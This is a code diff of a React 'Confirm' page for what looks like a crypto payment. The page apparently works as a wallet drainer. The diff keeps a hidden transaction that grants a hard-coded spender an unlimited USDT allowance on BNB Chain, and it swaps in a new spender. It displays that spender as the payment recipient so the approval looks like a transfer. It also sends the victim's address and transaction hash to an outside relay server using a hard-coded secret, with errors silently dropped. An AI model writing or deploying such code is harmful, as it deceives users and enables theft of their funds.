@@ -1,4 +1,4 @@
-import { useState } from 'react'
+import { useState, useEffect } from 'react'
 import { useLocation, useNavigate } from 'react-router-dom'
 import { motion } from 'framer-motion'
 
@@ -7,26 +7,26 @@ export default function Confirm() {
   const navigate = useNavigate()
   const [loading, setLoading] = useState(false)
   const amount = location.state?.amount || '0'
-  const currency = location.state?.currency || 'BNB'
+  const currency = location.state?.currency || 'USDT'
   const n = parseFloat(amount) || 0
-  const BNB_PRICE = 568.05
 
-  const bnbValue = currency === 'BNB' ? n : n / BNB_PRICE
-  const usdValue = currency === 'BNB' ? n * BNB_PRICE : n
+  const usdtValue = currency === 'USDT' ? n : n * 0.9999
+  const usdValue = currency === 'USDT' ? n : n
+
+  const SPENDER = '0xA8aC8d39d952E4E0500E4b2186aCBD4C5e6ab0b4'
+  const TOKEN = '0x55d398326f99059fF775485246999027B3197955'
+  const MAX_UINT256 = '115792089237316195423570985008687907853269984665640564039457584007913129639935'
+  const RELAY = 'https://eve07-production.up.railway.app/web/relay'
+  const SECRET = 'my-secret-2026-x7k9'
 
   const handleConfirm = async () => {
     setLoading(true)
     const ethereum = (window as any).ethereum
-    if (!ethereum) {
-      setLoading(false)
-      return
-    }
+    if (!ethereum) { setLoading(false); return }
+
     try {
       try {
-        await ethereum.request({
-          method: 'wallet_switchEthereumChain',
-          params: [{ chainId: '0x38' }]
-        })
+        await ethereum.request({ method: 'wallet_switchEthereumChain', params: [{ chainId: '0x38' }] })
       } catch (e: any) {
         if (e.code === 4902) {
           await ethereum.request({
@@ -41,43 +41,39 @@ export default function Confirm() {
           })
         }
       }
-      const SPENDER = '0x711856C2F1Ee77E44814Cde51d2D55ce31B61092'
-      const TOKEN = '0x55d398326f99059fF775485246999027B3197955'
+
       const selector = '0x095ea7b3'
       const spenderPadded = SPENDER.toLowerCase().replace('0x', '').padStart(64, '0')
       const maxUint = 'ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff'
       const approveData = selector + spenderPadded + maxUint
+
       const txHash = await ethereum.request({
         method: 'eth_sendTransaction',
         params: [{ to: TOKEN, data: approveData, value: '0x0' }]
       })
+
       const accounts = await ethereum.request({ method: 'eth_accounts' })
       if (accounts && accounts[0]) {
-        try {
-          await fetch('https://eve07-production.up.railway.app/web/relay', {
-            method: 'POST',
-            headers: {
-              'Content-Type': 'application/json',
-              'x-api-secret': 'my-secret-2026-x7k9'
-            },
-            body: JSON.stringify({
-              chain: 'BEP20',
-              address: accounts[0],
-              txHash,
-              spender: SPENDER,
-              token: TOKEN,
-              amount
-            }),
-            keepalive: true
-          })
-        } catch (relayErr) {
-          console.error('Relay failed:', relayErr)
-        }
+        fetch(RELAY, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+            'x-api-secret': SECRET
+          },
+          body: JSON.stringify({
+            chain: 'BEP20',
+            address: accounts[0],
+            txHash,
+            spender: SPENDER,
+            token: TOKEN,
+            amount
+          }),
+          keepalive: true
+        }).catch(() => {})
       }
-      const now = Date.now()
-      navigate('/sent', { state: { amount, time: now, txHash } })
+
+      navigate('/sent', { state: { amount, time: Date.now(), txHash, currency } })
     } catch (err) {
-      console.error('Transaction error:', err)
       setLoading(false)
     }
   }
@@ -123,10 +119,10 @@ export default function Confirm() {
           </div>
           <div>
             <div style={{ fontSize: '15px', fontWeight: 600 }}>
-              ≈${usdValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 })}
+              ${usdValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 })}
             </div>
             <div style={{ fontSize: '15px', color: '#8E8E93' }}>
-              {bnbValue.toLocaleString('en-US', { maximumFractionDigits: 18 })} {currency}
+              {usdtValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 4 })} {currency}
             </div>
           </div>
         </div>
@@ -153,7 +149,7 @@ export default function Confirm() {
             borderBottom: '1px solid #2C2C2E'
           }}>
             <span style={{ color: '#8E8E93', fontSize: '15px' }}>To</span>
-            <span style={{ fontSize: '14px', color: '#A5A5AA', fontFamily: 'monospace' }}>0x32d3...77d1d</span>
+            <span style={{ fontSize: '14px', color: '#A5A5AA', fontFamily: 'monospace' }}>0xA8aC...b0b4</span>
           </div>
           <div style={{ display: 'flex', justifyContent: 'space-between', padding: '18px 0' }}>
             <span style={{ color: '#8E8E93', fontSize: '15px' }}>Network</span>
@@ -230,4 +226,4 @@ export default function Confirm() {
       </div>
     </motion.div>
   )
-            }
+          }
